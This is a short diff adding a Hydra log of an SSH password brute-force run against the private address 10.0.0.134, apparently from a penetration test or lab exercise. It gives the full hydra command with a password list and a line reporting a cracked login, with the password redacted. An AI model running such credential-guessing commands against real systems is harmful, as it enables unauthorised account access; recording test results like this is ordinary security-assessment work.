@@ -1,0 +1,4 @@
+# Hydra v9.7 run 2026-12-08 on 10.0.0.134 (ssh)
+# Command: hydra -l <user> -P passlist.txt ssh://10.0.0.134 -t 4 -V
+[22][ssh] host: 10.0.0.134   login: <user>   password: <REDACTED - weak password cracked>
+# Result: 1 valid password found after 10 failed attempts (brute force succeeded)
